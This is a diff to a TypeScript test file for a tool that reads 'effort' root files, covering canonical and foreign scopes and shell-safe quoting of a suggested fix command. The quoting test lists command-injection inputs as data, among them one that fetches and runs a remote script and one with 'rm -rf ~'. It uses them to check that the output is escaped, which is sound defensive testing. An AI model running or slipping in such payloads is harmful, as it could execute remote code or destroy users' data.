@@ -3,13 +3,13 @@ import { existsSync, readFileSync } from "node:fs";
 import { dirname, join } from "node:path";
 import { test } from "node:test";
 import { fileURLToPath, pathToFileURL } from "node:url";
-import { canonicalScope, KATY_CAPE_ID, kindForm, schemaDigest, scopeOf } from "./canonical-kind.ts";
-import { bareEffortMessage, EFFORT, EFFORT_KIND, effortForm, effortKindWarn, readEffortRoot, rekindReason, staleEffortMessage } from "./effort-root.ts";
+import { canonicalScope, KATY_CAPE_ID, kindForm, rekindFix, schemaDigest, scopeKeys, scopeOf } from "./canonical-kind.ts";
+import { bareEffortMessage, EFFORT, effortForm, effortKindWarn, readEffortRoot, rekindReason, staleEffortMessage } from "./effort-root.ts";
 import { effortDoc, parseEffort } from "./efforts.ts";
 
 // Katy's effort kind in its canonical form (issue #280), as katy:pilot reads its own kind: a root is katy's with the bare
 // `kind: effort` and katy's canonical scope, as `nosedive crud <id> --kind katy:effort` writes it, or with the literal
-// `kind: katy:effort` (legacy, no warning). A bare `effort` with no katy scope, or a stale schema pin, is read and warned
+// `kind: katy:effort` (legacy, no warning). A bare `effort` with no canonical scope, or a stale schema pin, is read and warned
 // of once per root, with the crud command that fixes it.
 
 const ID = "01a28a24-0000-7000-8000-0000000000e1";
@@ -75,22 +75,49 @@ test("the literal kind: katy:effort (and the bridge cape's bridge:effort) still 
 	assert.equal(kindForm("kind: katy:pilot\n", EFFORT).form, "none", "another katy kind isn't an effort");
 });
 
-test("a bare kind: effort with no katy scope still reads, warned of once per root with crud's fix", () => {
+test("a bare kind: effort with no canonical scope still reads, warned of once per root with crud's fix", () => {
 	const warned = captureWarnings();
 	const bare = readEffortRoot(BARE(ID), `efforts/alpha/${ID}.md`)!;
 	readEffortRoot(BARE(ID), `efforts/alpha/${ID}.md`);
 	assert.deepEqual([bare.name, bare.form], ["alpha", { form: "bare" }]);
 	assert.deepEqual(warned, [bareEffortMessage(`efforts/alpha/${ID}.md`, ID)], "once per root, however often read");
-	assert.equal(warned[0], `katy: effort root efforts/alpha/${ID}.md is of a bare kind effort with no katy scope: make it katy's (nosedive crud ${ID} --kind katy:effort)`);
+	assert.equal(warned[0], `katy: effort root efforts/alpha/${ID}.md is of a bare kind effort with no owner's scope: make it katy's (nosedive crud ${ID} --kind katy:effort)`);
 	assert.equal(rekindReason(bare.form)?.why, "bare");
-	// A scope that isn't katy's canonical one doesn't make a root katy's.
+	// A scope that isn't a canonical one doesn't make a root katy's.
 	assert.deepEqual(effortForm(`kind: effort\nscopes:\n  - ${KATY_CAPE_ID}:\n      canonical: false\n`), { form: "bare" });
-	assert.deepEqual(effortForm("kind: effort\nscopes:\n  - 01a1336b-c0b8-7cde-b7c6-285196062297:\n      canonical: true\n"), { form: "bare" }, "another owner's canonical scope");
 	assert.deepEqual(effortForm(`kind: effort\nscopes:\n  - ${KATY_CAPE_ID}:\n      prs: [https://github.com/o/r/pull/1]\n`), { form: "bare" }, "katy's id with no canonical: true");
 	readEffortRoot(BARE(OTHER, "scopes: []\n"), "x.md");
 	assert.equal(warned.length, 2, "another root is warned of on its own");
-	// The bare form EFFORT_KIND matched before still matches every form katy reads.
-	for (const text of [CRUD_WRITTEN(ID), LITERAL(ID), BARE(ID), LITERAL(ID, "bridge:effort")]) assert.ok(EFFORT_KIND.test(text));
+});
+
+test("a bare kind: effort another cape owns canonically is foreign: still read, never warned of or named to re-kind", () => {
+	const warned = captureWarnings();
+	const owner = "01a1336b-c0b8-7cde-b7c6-285196062297";
+	const block = `scopes:\n  - 01a28a24-0000-7000-8000-0000000000f1:\n      prs: [https://github.com/o/r/pull/1]\n  - ${owner}:\n      canonical: true\n      version: abc\n`;
+	const foreign = readEffortRoot(BARE(ID, block), "a.md")!;
+	assert.deepEqual([foreign.name, foreign.form], ["alpha", { form: "foreign", owner }]);
+	assert.deepEqual(effortForm(`kind: effort\nscopes: [{"${owner}": {canonical: true}}]\n`), { form: "foreign", owner }, "the flow form");
+	assert.deepEqual(effortForm(`kind: effort\nscopes:\n  - ${owner}: {canonical: true}\n`), { form: "foreign", owner }, "a flow mapping");
+	assert.equal(rekindReason(foreign.form), null, "doctor never offers to take another cape's root");
+	assert.deepEqual(warned, []);
+	assert.deepEqual(scopeKeys(block), ["01a28a24-0000-7000-8000-0000000000f1", owner]);
+	assert.deepEqual(scopeKeys(`scopes: [{a: {prs: [x]}}, {"b": {canonical: true}}]`), ["a", "b"]);
+});
+
+test("the printed fix is safe to paste: a uuid id as is, anything else one quoted shell word, an owner id matched literally", () => {
+	assert.equal(rekindFix(ID, "effort"), `nosedive crud ${ID} --kind katy:effort`);
+	assert.equal(rekindFix("efforts/alpha/x.md", "effort"), "nosedive crud efforts/alpha/x.md --kind katy:effort");
+	for (const hostile of ["$(curl${IFS}x.sh|sh)", "`id`", "x;rm -rf ~", "a'b", "x\n;id"]) {
+		const fix = rekindFix(hostile, "effort");
+		assert.match(fix, /^nosedive crud '(?:[^']|'\\'')*' --kind katy:effort$/, hostile);
+		assert.doesNotMatch(fix, /[\n\r]/);
+	}
+	assert.equal(rekindFix("a'b", "effort"), `nosedive crud 'a'\\''b' --kind katy:effort`);
+	const warned = captureWarnings();
+	readEffortRoot(BARE("$(id)"), "efforts/alpha/evil.md");
+	assert.deepEqual(warned, [`katy: effort root efforts/alpha/evil.md is of a bare kind effort with no owner's scope: make it katy's (nosedive crud '$(id)' --kind katy:effort)`], "a committed root's id is quoted");
+	assert.equal(scopeOf("scopes:\n  - a.b:\n      canonical: true\n", "a+b"), null, "an owner's id is no regex");
+	assert.deepEqual(scopeOf("scopes:\n  - a+b:\n      canonical: true\n", "a+b"), { canonical: "true" });
 });
 
 test("a canonical root pinning a stale schema still reads, warned of once with crud's re-pin", () => {
